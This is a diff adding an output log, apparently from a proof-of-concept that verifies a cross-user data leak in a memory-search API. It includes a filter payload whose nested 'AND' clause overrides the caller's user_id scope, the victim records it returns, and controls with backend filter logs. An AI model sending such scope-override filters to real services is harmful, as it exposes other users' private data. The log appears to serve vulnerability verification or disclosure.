@@ -1,0 +1,33 @@
+# server ready: 200
+
+=== CONTROL B: filters={"user_id":"attacker"}  (no attacker/user_id collision)
+{"results":[{"id":"mem-attacker","memory":"ATTACKER row: my own note.","hash":"aaa","metadata":null,"score":0.9,"created_at":"2026-01-01T00:00:00+00:00","updated_at":"2026-01-01T00:00:00+00:00","user_id":"attacker","agent_id":"bot-a"}]}
+
+=== EXPLOIT A: filters={"user_id":"attacker","AND":[{"user_id":"victim"}]}
+{"results":[{"id":"mem-victim-1","memory":"VICTIM_SECRET_7f3a9: the production launch code is 4411.","hash":"bbb","metadata":null,"score":0.9,"created_at":"2026-01-01T00:00:00+00:00","updated_at":"2026-01-01T00:00:00+00:00","user_id":"victim","agent_id":"bot-v"},{"id":"mem-victim-2","memory":"VICTIM_SECRET_7f3a9: victim's private deployment token is tkn-9931.","hash":"ccc","metadata":null,"score":0.9,"created_at":"2026-01-01T00:00:00+00:00","updated_at":"2026-01-01T00:00:00+00:00","user_id":"victim","agent_id":"bot-v2"}]}
+
+=== VARIANT A2 (blocked): AND replaces the scope with a comparison op user_id != attacker
+    -> 500 before the store: process_telemetry_filters hashes filters['user_id'].encode(),
+       so a non-string overwritten scope dies at main.py:1491 (no store call is logged).
+{"detail":"Upstream provider error.","code":"unknown","request_id":"0fa963f1"}
+
+=== CONTROL C: identical conditions, AND key placed BEFORE the top-level user_id
+{"results":[{"id":"mem-attacker","memory":"ATTACKER row: my own note.","hash":"aaa","metadata":null,"score":0.9,"created_at":"2026-01-01T00:00:00+00:00","updated_at":"2026-01-01T00:00:00+00:00","user_id":"attacker","agent_id":"bot-a"}]}
+
+=== CONTROL D: AND changes a non-identity key only
+{"results":[]}
+
+=== CONTROL E: same victim condition under OR (passed through as $or, not flattened)
+{"results":[{"id":"mem-attacker","memory":"ATTACKER row: my own note.","hash":"aaa","metadata":null,"score":0.9,"created_at":"2026-01-01T00:00:00+00:00","updated_at":"2026-01-01T00:00:00+00:00","user_id":"attacker","agent_id":"bot-a"}]}
+
+=== store-side filter log (what vector_store.search/keyword_search actually received) ===
+{"kind": "search", "filters": {"user_id": "attacker"}}
+{"kind": "keyword_search", "filters": {"user_id": "attacker"}}
+{"kind": "search", "filters": {"user_id": "victim"}}
+{"kind": "keyword_search", "filters": {"user_id": "victim"}}
+{"kind": "search", "filters": {"user_id": "attacker"}}
+{"kind": "keyword_search", "filters": {"user_id": "attacker"}}
+{"kind": "search", "filters": {"user_id": "attacker", "agent_id": "bot-v"}}
+{"kind": "keyword_search", "filters": {"user_id": "attacker", "agent_id": "bot-v"}}
+{"kind": "search", "filters": {"user_id": "attacker", "$or": [{"user_id": "victim"}]}}
+{"kind": "keyword_search", "filters": {"user_id": "attacker", "$or": [{"user_id": "victim"}]}}
